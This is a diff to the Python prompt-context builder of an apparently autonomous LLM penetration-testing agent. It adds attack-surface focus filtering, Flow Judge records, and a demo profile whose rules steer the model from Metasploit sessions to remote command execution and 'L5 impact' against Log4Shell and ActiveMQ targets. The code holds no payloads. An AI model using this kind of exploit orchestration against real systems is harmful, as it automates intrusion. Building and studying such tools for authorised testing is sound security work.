@@ -1,6 +1,7 @@
 from __future__ import annotations
 
 import json
+import re
 from dataclasses import asdict
 from typing import Any
 
@@ -12,7 +13,7 @@ from agent.core.phases import PHASE_ORDER, normalize_phase
 from agent.core.policy import describe_mode, tool_mode_status
 from agent.core.prompt_slimming import compact_findings_for_prompt
 from agent.core.recap import build_session_recap
-from agent.core.run_state import RunState, ToolObservation
+from agent.core.run_state import PRESENTATION_DEMO_PORTS, RunState, ToolObservation, is_presentation_demo_profile
 from agent.core.skills import load_skill_memory
 from agent.core.tool_discovery import compact_tool_inventory
 from agent.core.tool_registry import ToolRegistry
@@ -42,10 +43,12 @@ def build_runtime_context(
     """Build the three-layer runtime context consumed by the LLM."""
 
     state.phase = normalize_phase(state.phase, default=state.phase)
+    sensitive_phase = state.phase in {"rce_confirmation", "impact_validation"}
+    observation_window = max(max_observations, 7) if sensitive_phase else max_observations
     visible_tools = registry.list(include_hidden=False)
-    open_services = [service for service in state.services if service.state == "open"]
-    salient_observations = select_salient_observations(state, registry, state.phase, max_items=max_observations)
-    failure_observations = select_failure_observations(state, registry, state.phase, max_items=max_observations)
+    open_services = _presentation_filtered_open_services(state)
+    salient_observations = select_salient_observations(state, registry, state.phase, max_items=observation_window)
+    failure_observations = select_failure_observations(state, registry, state.phase, max_items=observation_window)
     session_recap = build_session_recap(
         state,
         session_index=session_index,
@@ -58,6 +61,9 @@ def build_runtime_context(
     tool_policy = _tool_policy_rows(visible_tools, state.intent.mode)
     primary_control_path = select_primary_control_path(state, max_items=max_items)
     surface_queue = attack_surface_queue(state, max_items=max_items)
+    if _presentation_profile_active(state):
+        surface_queue = _presentation_filtered_attack_surfaces(surface_queue)
+        primary_control_path = _presentation_primary_control_path(primary_control_path, surface_queue)
     budget_guard = _budget_guard(state, remaining_steps=remaining_steps)
     working_window = {
         "run": {
@@ -66,6 +72,8 @@ def build_runtime_context(
             "mode": state.intent.mode,
             "planner": state.intent.planner,
             "phase": state.phase,
+            "presentation_profile": state.intent.presentation_profile or "",
+            "presentation_profile_active": _presentation_profile_active(state),
             "target_input_type": state.intent.target_input_type,
             "selected_target": state.selected_target,
             "target_selection_confirmed": state.target_selection_confirmed,
@@ -119,7 +127,10 @@ def build_runtime_context(
             "coverage_gaps": _coverage_gaps(state),
             "work_orders": work_order_rows(state, max_items=max_items),
             "service_lifecycle_ledger": service_lifecycle_ledger(state, max_items=max_items),
+            "flow_judgements": _slim_flow_judgements(state.flow_judgements),
+            "flow_judge_contract": _flow_judge_contract(),
             "ttp_playbooks": _ttp_playbooks(),
+            "presentation": _presentation_context(state),
             "agent_role_workflow": _agent_role_workflow(),
         },
         "attack_path_manager": {
@@ -159,17 +170,21 @@ def build_runtime_context(
                 "If attack_surface_focus is set, keep validation/RCE/impact attempts on that selected surface until it is exhausted, "
                 "the operator changes focus, or a tool result proves it is blocked by a missing external fact. "
                 "Use other surfaces only for low-risk context or after the selected path has a clear blocker. "
-                "After focus selection, first prove an exploitable channel or command primitive on this surface before asking for post-primitive direction or L5 objective."
+                "After focus selection, first prove an exploitable channel or command primitive on this surface. "
+                "Evidence that suggests L4/L5 capability before operator direction should establish command_primitive first, not skip directly to final L4/L5 completion."
             ),
             "channel_confirmation_rule": (
                 "Post-L3 work has a channel-confirmation step: prove the selected vulnerability/service can actually execute, return output, read back proof, "
                 "or produce target-origin callback/impact evidence. This proof is generic and LLM-driven: inspect local tools/source, create artifacts, run listeners, "
-                "trigger the candidate path, and observe logs/readback before claiming command primitive, L4, or L5."
+                "trigger the candidate path, and observe logs/readback. Once hard evidence appears, return evidence_judgements so command_primitive is marked for the selected focus; "
+                "then wait for the operator's L4/L5 direction before treating L4/L5 as the completed branch."
             ),
             "operator_control_strategy": state.operator_control_strategy or {},
             "operator_control_strategy_rule": (
                 "If set, use this operator decision only after a command primitive or feedback-capable control path has already been proven. "
-                "It chooses the post-primitive direction: pursue feedback-capable L4, move directly to L5 impact, or make one short L4 attempt before L5. "
+                "It chooses the post-primitive direction: pursue feedback-capable L4 only, move directly to L5 impact, or complete L4 first and then L5. "
+                "For the L4-then-L5 direction, do not ask for L5 before the L4 command branch completes unless Flow Judge explicitly advances a blocked/unavailable L4-first attempt to impact_validation. "
+                "If matching L4/L5 capability evidence already exists from channel confirmation, promote it after this selection instead of repeating the same proof. "
                 "It is visible guidance, not a hidden state flag."
             ),
             "operator_l4_command": state.operator_l4_command or {},
@@ -188,7 +203,8 @@ def build_runtime_context(
             "budget_guard": budget_guard,
             "proof_preference": (
                 "Separate evidence layers: command primitive, L4 control channel, and L5 impact. Prefer a real session or Kali-initiated remote command output for L4. "
-                "If the exploit is blind, use a target-readable proof file or OOB callback/listener to prove a command primitive. In full_lab, a proven command primitive can be used for L5 impact even when no persistent session exists."
+                "If the exploit is blind, use a target-readable proof file or OOB callback/listener to prove a command primitive. In full_lab, a proven command primitive can be used for L5 impact even when no persistent session exists. "
+                "L4/L5 evidence observed before the operator branch is capability evidence; the workflow still proceeds through command_primitive -> operator direction -> selected L4/L5 confirmation -> operator command/impact objective."
             ),
         },
         "kali_shell_workspace": kali_shell_workspace,
@@ -230,6 +246,7 @@ def build_runtime_context(
             "hypotheses": [asdict(hypothesis) for hypothesis in state.hypotheses[:max_items]],
             "service_judgements": [asdict(judgement) for judgement in state.service_judgements[:max_items]],
             "model_evidence_judgements": [asdict(judgement) for judgement in state.model_evidence_judgements[-max_items:]],
+            "flow_judgements": [asdict(judgement) for judgement in state.flow_judgements[-max_items:]],
             "recommended_skills": _skill_recommendation_rows(state.recommended_skills, max_items=max_items),
             "next_actions_from_observer": list(state.next_actions),
             "attack_paths": compact_attack_paths(state, max_items=max_items),
@@ -389,6 +406,11 @@ def prompt_context_from_runtime(context: dict[str, Any]) -> dict[str, Any]:
     """
 
     working = dict(context.get("working_window") or {})
+    run = working.get("run") if isinstance(working.get("run"), dict) else {}
+    attack_path_manager = working.get("attack_path_manager") if isinstance(working.get("attack_path_manager"), dict) else {}
+    focus_raw = _runtime_attack_surface_focus(run, attack_path_manager)
+    session_recap = context.get("session_recap") if isinstance(context.get("session_recap"), dict) else {}
+    session_recap = _focus_session_recap_for_delta(session_recap, focus_raw)
     detailed_tools = working.pop("available_tools", []) if isinstance(working.get("available_tools"), list) else []
     working["tool_index"] = [
         {
@@ -407,7 +429,7 @@ def prompt_context_from_runtime(context: dict[str, Any]) -> dict[str, Any]:
         working["response_contract"] = _slim_response_contract(working["response_contract"])
     return {
         "kind": "runtime_context_delta_v1",
-        "session_recap": context.get("session_recap") if isinstance(context.get("session_recap"), dict) else {},
+        "session_recap": session_recap,
         "working_window": working,
     }
 
@@ -434,10 +456,27 @@ def prompt_delta_from_runtime(context: dict[str, Any]) -> dict[str, Any]:
     hypotheses = state.get("hypotheses") if isinstance(state.get("hypotheses"), list) else []
     service_judgements = state.get("service_judgements") if isinstance(state.get("service_judgements"), list) else []
     model_evidence_judgements = state.get("model_evidence_judgements") if isinstance(state.get("model_evidence_judgements"), list) else []
+    flow_judgements = state.get("flow_judgements") if isinstance(state.get("flow_judgements"), list) else []
     attack_paths = state.get("attack_paths") if isinstance(state.get("attack_paths"), list) else []
     attack_surfaces = state.get("attack_surface_queue") if isinstance(state.get("attack_surface_queue"), list) else []
     recommended_skills = state.get("recommended_skills") if isinstance(state.get("recommended_skills"), list) else []
     attack_path_manager = working.get("attack_path_manager") if isinstance(working.get("attack_path_manager"), dict) else {}
+    presentation = attack_chain.get("presentation") if isinstance(attack_chain.get("presentation"), dict) else {}
+    success_levels = attack_chain.get("success_levels") if isinstance(attack_chain.get("success_levels"), dict) else {}
+    focus_raw = _runtime_attack_surface_focus(run, attack_path_manager)
+    active_attack_surfaces = _dedupe_focus_surface_rows(
+        _focus_filtered_items(attack_surfaces, focus_raw, fallback=focus_raw)
+    )
+    focused_hypotheses = _focus_filtered_items(hypotheses, focus_raw)
+    focused_attack_paths = _focus_filtered_items(attack_paths, focus_raw)
+    focused_evidence_judgements = _focus_filtered_items(model_evidence_judgements, focus_raw, keep_ambiguous=True)
+    proof_attempts = (
+        attack_path_manager.get("active_control_proof_attempts")
+        if isinstance(attack_path_manager.get("active_control_proof_attempts"), list)
+        else []
+    )
+    focused_proof_attempts = _focus_filtered_items(proof_attempts, focus_raw)
+    out_of_focus_surface_count = _out_of_focus_count(attack_surfaces, focus_raw)
     tool_index = working.get("tool_index") if isinstance(working.get("tool_index"), list) else []
     if not tool_index:
         detailed_tools = working.get("available_tools") if isinstance(working.get("available_tools"), list) else []
@@ -503,19 +542,25 @@ def prompt_delta_from_runtime(context: dict[str, Any]) -> dict[str, Any]:
             "last_control_reason": str(run.get("last_control_reason") or "")[:300],
         },
         "budget": response_contract.get("budget") if isinstance(response_contract.get("budget"), dict) else {},
-        "success_levels": attack_chain.get("success_levels") if isinstance(attack_chain.get("success_levels"), dict) else {},
+        "success_levels": success_levels,
         "mode_target": response_contract.get("mode_completion_target"),
-        "next_actions": list(working.get("next_actions_from_observer") or compact_summary.get("next_actions") or [])[:6],
-        "coverage_gaps": list(attack_chain.get("coverage_gaps") or compact_summary.get("coverage_gaps") or [])[:6],
+        "next_actions": _focus_filtered_text_items(
+            list(working.get("next_actions_from_observer") or compact_summary.get("next_actions") or []),
+            focus_raw,
+        )[:6],
+        "coverage_gaps": _focus_filtered_text_items(
+            list(attack_chain.get("coverage_gaps") or compact_summary.get("coverage_gaps") or []),
+            focus_raw,
+        )[:6],
         "proof_rules": {
             "fast_discovery_followup": (
                 "rustscan/masscan are fast port finders; follow with nmap service_version and per-port HTTP fingerprints before branch selection."
             ),
             "channel_confirmation": (
-                "After L3 focus selection, first prove an exploitable channel or command primitive on that surface before post-primitive direction or L5 goal selection."
+                "After L3 focus selection, first prove an exploitable channel or command primitive on that surface. L4/L5-looking evidence at this point is capability evidence that should mark command_primitive and trigger the post-primitive operator direction branch."
             ),
             "post_primitive_direction": (
-                "Choose feedback-capable L4 vs direct L5 only after command primitive or L4 proof exists."
+                "Choose feedback-capable L4 vs direct L5 only after command primitive proof exists; then promote matching pre-existing L4/L5 capability evidence or run the missing confirmation step."
             ),
             "l4_operator_command": (
                 "If the operator chooses feedback-capable L4 and L4 exists, ask for/obey the operator L4 command and return target-side output before moving on."
@@ -524,7 +569,22 @@ def prompt_delta_from_runtime(context: dict[str, Any]) -> dict[str, Any]:
                 "When recent tool output or raw artifact evidence proves command primitive, feedback-capable L4, or L5 impact, return a compact control JSON with evidence_judgements. "
                 "Do not wait for a tool-specific parser. If evidence is insufficient, say so and continue the exact proof-loop stage."
             ),
+            "active_focus": (
+                "When active_attack_surface is present, it is the only active validation/RCE/impact branch in this runtime delta. "
+                "Other discovered or previously validated surfaces are backlog until the operator changes focus or this focus is exhausted."
+            ),
+            "flow_judge": (
+                "Semantic allow/defer and control-transition decisions are reviewed by a Flow Judge subagent. "
+                "Request plausible same-focus actions normally and cite evidence_judgements for state advancement."
+            ),
         },
+        "active_attack_surface": _slim_attack_surface_focus(_active_surface_for_focus(focus_raw, attack_surfaces)),
+        "out_of_focus_attack_surface_count": out_of_focus_surface_count,
+        "out_of_focus_attack_surface_rule": (
+            "Backlog only: do not choose validation/RCE/impact tools for these surfaces in this branch unless the operator changes focus or the active focus is exhausted."
+            if focus_raw and out_of_focus_surface_count
+            else ""
+        ),
         "primary_control_path": _slim_primary_control_path(
             attack_path_manager.get("primary_control_path") if isinstance(attack_path_manager.get("primary_control_path"), dict) else {}
         ),
@@ -549,17 +609,20 @@ def prompt_delta_from_runtime(context: dict[str, Any]) -> dict[str, Any]:
         "budget_guard": attack_path_manager.get("budget_guard") if isinstance(attack_path_manager.get("budget_guard"), dict) else {},
         "active_control_proof_attempts": [
             _slim_control_proof_attempt(item)
-            for item in list(attack_path_manager.get("active_control_proof_attempts") or [])[:2]
+            for item in list(focused_proof_attempts if focus_raw else proof_attempts)[:2]
             if isinstance(item, dict)
         ],
         "open_services": _slim_services_for_delta(services),
-        "hypotheses": _slim_hypotheses_for_delta(hypotheses),
+        "hypotheses": _slim_hypotheses_for_delta(focused_hypotheses if focus_raw else hypotheses),
+        "out_of_focus_hypothesis_count": max(0, len(hypotheses) - len(focused_hypotheses)) if focus_raw else 0,
         "service_judgements": _slim_service_judgements_for_delta(service_judgements),
-        "model_evidence_judgements": _slim_model_evidence_judgements_for_delta(model_evidence_judgements),
-        "attack_surface_queue": _slim_attack_surfaces_for_delta(attack_surfaces),
-        "attack_surface_focus": _slim_attack_surface_focus(
-            attack_path_manager.get("attack_surface_focus") if isinstance(attack_path_manager.get("attack_surface_focus"), dict) else {}
+        "model_evidence_judgements": _slim_model_evidence_judgements_for_delta(
+            focused_evidence_judgements if focus_raw else model_evidence_judgements
         ),
+        "flow_judgements": _slim_flow_judgements_for_delta(flow_judgements if focus_raw else flow_judgements),
+        "attack_surface_queue": _slim_attack_surfaces_for_delta(active_attack_surfaces if focus_raw else attack_surfaces),
+        "attack_surface_focus": _slim_attack_surface_focus(focus_raw),
+        "presentation": _slim_presentation_context(presentation, run=run, success_levels=success_levels),
         "operator_control_strategy": _slim_operator_decision(
             attack_path_manager.get("operator_control_strategy") if isinstance(attack_path_manager.get("operator_control_strategy"), dict) else {}
         ),
@@ -569,9 +632,20 @@ def prompt_delta_from_runtime(context: dict[str, Any]) -> dict[str, Any]:
         "operator_impact_goal": _slim_operator_decision(
             attack_path_manager.get("operator_impact_goal") if isinstance(attack_path_manager.get("operator_impact_goal"), dict) else {}
         ),
-        "attack_paths": _slim_attack_paths_for_delta(attack_paths),
-        "latest_observations": [_slim_prompt_observation(item) for item in recent_observations[-3:]],
-        "latest_failures": [_slim_prompt_observation(item) for item in recent_failures[-3:]],
+        "attack_paths": _slim_attack_paths_for_delta(focused_attack_paths if focus_raw else attack_paths),
+        "latest_observation_limit": 4 if run.get("phase") in {"rce_confirmation", "impact_validation"} else 3,
+        "latest_observations": [
+            _slim_prompt_observation(item)
+            for item in recent_observations[
+                -(4 if run.get("phase") in {"rce_confirmation", "impact_validation"} else 3) :
+            ]
+        ],
+        "latest_failures": [
+            _slim_prompt_observation(item)
+            for item in recent_failures[
+                -(4 if run.get("phase") in {"rce_confirmation", "impact_validation"} else 3) :
+            ]
+        ],
         "tool_policy": {
             "callable_sample": list(risk_mode.get("callable_tool_ids") or [])[:16],
             "gate_sample": list(risk_mode.get("gate_tool_ids") or [])[:12],
@@ -584,10 +658,242 @@ def prompt_delta_from_runtime(context: dict[str, Any]) -> dict[str, Any]:
         },
         "kali_shell_workspace": shell_workspace,
         "operator_rule": (
-            "Choose the next step from this delta. If detail is missing, use resource_read, tool_search, "
-            "tool_detail, skill_search, or skill_load rather than asking the operator prematurely."
+            "Choose the next step from this delta. If active_attack_surface is set, keep validation/RCE/impact work on it; "
+            "use out-of-focus services only as passive background unless the operator changes focus or this focus is exhausted. "
+            "If detail is missing, use resource_read, tool_search, tool_detail, skill_search, or skill_load rather than asking the operator prematurely."
         ),
     }
+
+
+def _runtime_attack_surface_focus(run: dict[str, Any], attack_path_manager: dict[str, Any]) -> dict[str, Any]:
+    manager_focus = attack_path_manager.get("attack_surface_focus")
+    if isinstance(manager_focus, dict) and manager_focus:
+        return manager_focus
+    run_focus = run.get("attack_surface_focus")
+    if isinstance(run_focus, dict) and run_focus:
+        return run_focus
+    return {}
+
+
+def _focus_filtered_items(
+    items: list[Any],
+    focus: dict[str, Any],
+    *,
+    fallback: dict[str, Any] | None = None,
+    keep_ambiguous: bool = False,
+) -> list[Any]:
+    if not focus:
+        return list(items)
+    rows: list[Any] = []
+    for item in items:
+        if not isinstance(item, dict):
+            continue
+        if _item_matches_attack_surface_focus(item, focus):
+            rows.append(item)
+            continue
+        if keep_ambiguous and not _item_has_explicit_focus_marker(item):
+            rows.append(item)
+    if rows:
+        return rows
+    return [fallback] if isinstance(fallback, dict) and fallback else []
+
+
+def _active_surface_for_focus(focus: dict[str, Any], surfaces: list[Any]) -> dict[str, Any]:
+    if not focus:
+        return {}
+    for surface in surfaces:
+        if isinstance(surface, dict) and _item_matches_attack_surface_focus(surface, focus):
+            return surface
+    return focus
+
+
+def _out_of_focus_count(items: list[Any], focus: dict[str, Any]) -> int:
+    if not focus:
+        return 0
+    return sum(
+        1
+        for item in items
+        if isinstance(item, dict) and not _item_matches_attack_surface_focus(item, focus)
+    )
+
+
+def _dedupe_focus_surface_rows(items: list[Any]) -> list[Any]:
+    rows: list[Any] = []
+    seen: set[tuple[str, str]] = set()
+    for item in items:
+        if not isinstance(item, dict):
+            continue
+        key = (_focus_target(item), _focus_port(item) or _normalize_focus_text(str(item.get("service") or "")))
+        if key in seen:
+            continue
+        seen.add(key)
+        rows.append(item)
+    return rows
+
+
+def _focus_session_recap_for_delta(recap: dict[str, Any], focus: dict[str, Any]) -> dict[str, Any]:
+    if not focus or not isinstance(recap, dict):
+        return recap
+    compact = dict(recap)
+    known_state = dict(compact.get("known_state") or {})
+    hypotheses = known_state.get("hypotheses") if isinstance(known_state.get("hypotheses"), list) else []
+    focused_hypotheses = _focus_filtered_items(hypotheses, focus)
+    known_state["hypotheses"] = focused_hypotheses
+    known_state["out_of_focus_hypothesis_count"] = max(0, len(hypotheses) - len(focused_hypotheses))
+    known_state["attack_surface_focus"] = _slim_attack_surface_focus(focus)
+    compact["known_state"] = known_state
+    next_steps = list(compact.get("next_steps") or [])
+    compact["next_steps"] = _focus_filtered_text_items(next_steps, focus)[: len(next_steps)]
+    questions = list(compact.get("open_questions") or [])
+    focus_label = _focus_label(focus)
+    questions.insert(
+        0,
+        f"Operator-selected attack surface is active: {focus_label}. Keep validation/RCE/impact work on this focus.",
+    )
+    compact["open_questions"] = questions[:6]
+    return compact
+
+
+def _item_matches_attack_surface_focus(item: dict[str, Any], focus: dict[str, Any]) -> bool:
+    if not focus:
+        return True
+    focus_target = _focus_target(focus)
+    item_target = _focus_target(item)
+    if focus_target and item_target and focus_target != item_target:
+        return False
+
+    focus_cve = _focus_cve(focus)
+    item_cve = _focus_cve(item)
+    item_text = _focus_text(item)
+    focus_text = _focus_text(focus)
+    if focus_cve:
+        cves_in_item = {match.lower() for match in re.findall(r"cve-\d{4}-\d{4,7}", item_text, re.IGNORECASE)}
+        if item_cve and item_cve != focus_cve:
+            return False
+        if cves_in_item and focus_cve not in cves_in_item:
+            return False
+        if item_cve == focus_cve or focus_cve in cves_in_item:
+            return True
+
+    focus_port = _focus_port(focus)
+    item_port = _focus_port(item)
+    if focus_port and item_port:
+        return focus_port == item_port
+
+    focus_service = _normalize_focus_text(str(focus.get("service") or ""))
+    item_service = _normalize_focus_text(str(item.get("service") or ""))
+    if focus_service and item_service and focus_service == item_service:
+        return True
+
+    if _focus_family_matches(focus_text, item_text):
+        return True
+
+    focus_id = _normalize_focus_text(str(focus.get("id") or ""))
+    item_id = _normalize_focus_text(str(item.get("id") or ""))
+    return bool(focus_id and item_id and focus_id == item_id)
+
+
+def _item_has_explicit_focus_marker(item: dict[str, Any]) -> bool:
+    text = _focus_text(item)
+    if re.search(r"cve-\d{4}-\d{4,7}", text, re.IGNORECASE):
+        return True
+    if _focus_port(item):
+        return True
+    return any(token in text for token in ("log4j", "log4shell", "jndi", "activemq", "openwire", "apachemq"))
+
+
+def _focus_family_matches(focus_text: str, item_text: str) -> bool:
+    if any(token in focus_text for token in ("cve-2021-44228", "log4j", "log4shell", "jndi")):
+        return any(token in item_text for token in ("cve-2021-44228", "log4j", "log4shell", "jndi"))
+    if any(token in focus_text for token in ("cve-2023-46604", "activemq", "openwire", "apachemq")):
+        return any(token in item_text for token in ("cve-2023-46604", "activemq", "openwire", "apachemq"))
+    return False
+
+
+def _focus_text(item: dict[str, Any]) -> str:
+    return json.dumps(item or {}, ensure_ascii=False, sort_keys=True, default=str).lower()
+
+
+def _focus_target(item: dict[str, Any]) -> str:
+    for key in ("target", "host", "rhost", "rhosts"):
+        value = str(item.get(key) or "").strip()
+        if value:
+            return value.split("/")[0].split(":")[0].strip("[]").lower()
+    return ""
+
+
+def _focus_cve(item: dict[str, Any]) -> str:
+    value = str(item.get("cve") or "").strip().lower()
+    if value:
+        return value
+    match = re.search(r"cve-\d{4}-\d{4,7}", _focus_text(item), re.IGNORECASE)
+    return match.group(0).lower() if match else ""
+
+
+def _focus_port(item: dict[str, Any]) -> str:
+    for key in ("port", "rport", "target_port"):
+        value = str(item.get(key) or "").strip()
+        if value.isdigit():
+            return value
+    service = str(item.get("service") or "")
+    match = re.search(r"(?<!\d)(\d{2,5})(?!\d)", service)
+    if match:
+        return match.group(1)
+    text = _focus_text(item)
+    match = re.search(r"https?://[^/:\s]+:(\d{2,5})", text)
+    return match.group(1) if match else ""
+
+
+def _normalize_focus_text(value: str) -> str:
+    return re.sub(r"[^a-z0-9]+", "", value.lower())
+
+
+def _focus_label(focus: dict[str, Any]) -> str:
+    pieces = [
+        str(focus.get("target") or ""),
+        str(focus.get("service") or ""),
+        str(focus.get("cve") or ""),
+        str(focus.get("title") or ""),
+    ]
+    return " ".join(piece for piece in pieces if piece).strip()[:220] or "selected attack surface"
+
+
+def _focus_filtered_text_items(items: list[Any], focus: dict[str, Any]) -> list[Any]:
+    if not focus:
+        return list(items)
+    rows: list[Any] = []
+    for item in items:
+        text = _focus_text(item if isinstance(item, dict) else {"value": item})
+        if _text_item_matches_focus(text, focus):
+            rows.append(item)
+    return rows
+
+
+def _text_item_matches_focus(text: str, focus: dict[str, Any]) -> bool:
+    if not focus:
+        return True
+    focus_text = _focus_text(focus)
+    if _focus_family_matches(focus_text, text):
+        return True
+    focus_family_tokens = ("log4j", "log4shell", "jndi") if any(token in focus_text for token in ("log4j", "log4shell", "jndi", "cve-2021-44228")) else (
+        ("activemq", "openwire", "apachemq") if any(token in focus_text for token in ("activemq", "openwire", "apachemq", "cve-2023-46604")) else ()
+    )
+    if focus_family_tokens:
+        if any(token in text for token in focus_family_tokens):
+            return True
+        other_family_tokens = ("activemq", "openwire", "apachemq") if focus_family_tokens[0] == "log4j" else ("log4j", "log4shell", "jndi")
+        if any(token in text for token in other_family_tokens):
+            return False
+    focus_port = _focus_port(focus)
+    if focus_port and focus_port in text:
+        return True
+    focus_target = _focus_target(focus)
+    if focus_target and focus_target in text:
+        return True
+    focus_cve = _focus_cve(focus)
+    if focus_cve and focus_cve in text:
+        return True
+    return not any(token in text for token in ("log4j", "log4shell", "jndi", "activemq", "openwire", "apachemq"))
 
 
 def _prioritized_tool_index_sample(
@@ -739,6 +1045,65 @@ def _slim_model_evidence_judgements_for_delta(judgements: list[Any]) -> list[dic
     return rows
 
 
+def _slim_flow_judgements(judgements: list[Any]) -> list[dict[str, Any]]:
+    rows: list[dict[str, Any]] = []
+    for judgement in judgements[-8:]:
+        if not isinstance(judgement, dict):
+            try:
+                judgement = asdict(judgement)
+            except TypeError:
+                continue
+        rows.append(
+            {
+                "id": judgement.get("id"),
+                "decision_kind": judgement.get("decision_kind"),
+                "decision": judgement.get("decision"),
+                "status": judgement.get("status"),
+                "phase": judgement.get("phase"),
+                "next_phase": judgement.get("next_phase"),
+                "target": judgement.get("target"),
+                "service": judgement.get("service"),
+                "cve": judgement.get("cve"),
+                "focus_alignment": judgement.get("focus_alignment"),
+                "reason": _compact_prompt_text(judgement.get("reason") or "", limit=180),
+                "required_next_step": _compact_prompt_text(judgement.get("required_next_step") or "", limit=160),
+                "level": judgement.get("level"),
+                "confidence": judgement.get("confidence"),
+            }
+        )
+    return rows
+
+
+def _slim_flow_judgements_for_delta(judgements: list[Any]) -> list[dict[str, Any]]:
+    rows: list[dict[str, Any]] = []
+    for judgement in judgements[-8:]:
+        if not isinstance(judgement, dict):
+            try:
+                judgement = asdict(judgement)
+            except TypeError:
+                continue
+        rows.append(
+            {
+                "id": judgement.get("id"),
+                "decision_kind": judgement.get("decision_kind"),
+                "decision": judgement.get("decision"),
+                "status": judgement.get("status"),
+                "phase": judgement.get("phase"),
+                "next_phase": judgement.get("next_phase"),
+                "target": judgement.get("target"),
+                "service": judgement.get("service"),
+                "cve": judgement.get("cve"),
+                "focus_alignment": judgement.get("focus_alignment"),
+                "reason": _compact_prompt_text(judgement.get("reason") or "", limit=180),
+                "required_next_step": _compact_prompt_text(judgement.get("required_next_step") or "", limit=160),
+                "level": judgement.get("level"),
+                "confidence": judgement.get("confidence"),
+                "evidence_refs": list(judgement.get("evidence_refs") or [])[:3],
+            }
+        )
+    return rows
+
+
 def _slim_attack_paths_for_delta(paths: list[Any]) -> list[dict[str, Any]]:
     rows: list[dict[str, Any]] = []
     for path in paths[:5]:
@@ -854,6 +1219,95 @@ def _slim_primary_control_candidate(candidate: dict[str, Any]) -> dict[str, Any]
         "recommended_next_goal": candidate.get("recommended_next_goal"),
         "followup": candidate.get("followup"),
     }
+
+
+def _slim_presentation_context(
+    presentation: dict[str, Any],
+    *,
+    run: dict[str, Any] | None = None,
+    success_levels: dict[str, Any] | None = None,
+) -> dict[str, Any]:
+    if not isinstance(presentation, dict) or not presentation or not bool(presentation.get("active")):
+        return {}
+
+    run = run if isinstance(run, dict) else {}
+    success_levels = success_levels if isinstance(success_levels, dict) else {}
+    stage = _presentation_prompt_stage(run, success_levels)
+
+    def _slim_route(route: dict[str, Any]) -> dict[str, Any]:
+        if not isinstance(route, dict) or not route:
+            return {}
+        row = {
+            "surface": route.get("surface") if isinstance(route.get("surface"), dict) else {},
+            "successful_run_example": route.get("successful_run_example"),
+            "known_good_evidence": list(route.get("known_good_evidence") or [])[:3],
+            "sink_priority": list(route.get("sink_priority") or [])[:2],
+            "notes": list(route.get("notes") or [])[:3],
+        }
+        if stage in {"channel_confirmation", "operator_objective_execution"}:
+            row["exploit_recipe"] = list(route.get("exploit_recipe") or [])[:4]
+            row["reference_recipe"] = list(route.get("reference_recipe") or [])[:4]
+        if stage == "operator_objective_execution":
+            row["post_primitive_sequence"] = list(route.get("post_primitive_sequence") or [])[:4]
+        return row
+
+    return {
+        "active": bool(presentation.get("active")),
+        "profile": presentation.get("profile"),
+        "stage": stage,
+        "demo_ports": list(presentation.get("demo_ports") or [])[:4],
+        "demo_order": list(presentation.get("demo_order") or [])[:4],
+        "demo_focus": list(presentation.get("demo_focus") or [])[:4],
+        "goal": presentation.get("goal"),
+        "stage_rule": _presentation_stage_rule(stage),
+        "primary_route": _slim_route(presentation.get("primary_route") if isinstance(presentation.get("primary_route"), dict) else {}),
+        "secondary_route": _slim_route(presentation.get("secondary_route") if isinstance(presentation.get("secondary_route"), dict) else {}),
+        "reference_playbooks": list(presentation.get("reference_playbooks") or [])[:4],
+        "narrowing_rule": presentation.get("narrowing_rule"),
+    }
+
+
+def _presentation_prompt_stage(run: dict[str, Any], success_levels: dict[str, Any]) -> str:
+    if not bool(run.get("attack_surface_selection_confirmed")) and not bool(run.get("attack_surface_focus")):
+        return "candidate_selection"
+    if not bool(success_levels.get("command_primitive") or success_levels.get("l4_control")):
+        return "channel_confirmation"
+    if not bool(run.get("operator_control_strategy_confirmed")):
+        return "operator_direction_required"
+    strategy = run.get("operator_control_strategy") if isinstance(run.get("operator_control_strategy"), dict) else {}
+    strategy_id = str(strategy.get("id") or "").strip()
+    if strategy_id in {"feedback_l4", "l4_only"} and not bool(run.get("operator_l4_command_confirmed")):
+        return "l4_command_required"
+    if strategy_id in {"parallel_minimal_proof", "l4_then_l5"} and not bool(run.get("operator_l4_command_confirmed")):
+        return "l4_command_required"
+    if strategy_id in {"parallel_minimal_proof", "l4_then_l5", "direct_l5", "impact_l5"} and not bool(run.get("operator_impact_goal_confirmed")):
+        return "impact_goal_required"
+    return "operator_objective_execution"
+
+
+def _presentation_stage_rule(stage: str) -> str:
+    rules = {
+        "candidate_selection": (
+            "Only use the demo bundle to form/validate L2/L3 candidates and present the L3 focus choice. "
+            "If the current open-service/marker evidence matches tcp:8080 Log4Shell or tcp:61616 ActiveMQ, return compact "
+            "hypotheses with status validation_evidence_seen/validated so the harness can offer the normal L3 focus branch. "
+            "Do not call exploit/session/action tools yet."
+        ),
+        "channel_confirmation": (
+            "The operator has selected a focus. Use the known-good route to prove command primitive/channel on that selected surface. "
+            "Prefer the exact registered tool call in exploit_recipe before module search/options/console RPC. "
+            "If Metasploit output says 'Command shell session ... opened' or session_list shows a session for the selected target, "
+            "immediately return evidence_judgements for command_primitive and l4_control; do not read files or rediscover modules. "
+            "Do not run operator L4/L5 objective commands yet."
+        ),
+        "operator_direction_required": (
+            "A command primitive or control capability is proven. Ask the operator whether to run L4 only, direct L5, or L4 then L5."
+        ),
+        "l4_command_required": "Ask for and execute the operator's L4 command through the established feedback-capable channel.",
+        "impact_goal_required": "Ask for the operator's concrete L5 impact objective before running impact commands.",
+        "operator_objective_execution": "Execute only the operator-selected L4/L5 objective and verify target-side evidence.",
+    }
+    return rules.get(stage, "")
 
 
 def _slim_linked_attack_path(path: dict[str, Any]) -> dict[str, Any]:
@@ -1296,6 +1750,7 @@ def _prioritize_evidence_findings(findings: list[dict[str, Any]]) -> list[dict[s
         "model_evidence_judgement",
         "access_check",
         "metasploit_session",
+        "metasploit_workspace_state",
         "metasploit_payload_delivery",
         "metasploit_command_proof_pending",
         "credential_candidate_result",
@@ -1350,6 +1805,16 @@ def _slim_finding_for_delta(finding: dict[str, Any]) -> dict[str, Any]:
         "evidence_source",
         "target_side_evidence",
         "confidence",
+        "session_id",
+        "session_type",
+        "info",
+        "tunnel",
+        "via",
+        "workspace",
+        "counts",
+        "sessions",
+        "jobs",
+        "local_handler_lifecycle",
     }
     row = {key: finding.get(key) for key in keep if key in finding}
     for key in ("summary", "proof_required", "guidance", "retry_guidance", "error", "command"):
@@ -1425,6 +1890,11 @@ def _stable_prefix(state: RunState, scope: Scope, registry: ToolRegistry) -> dic
 
 
 def _run_goal(state: RunState) -> str:
+    if _presentation_profile_active(state):
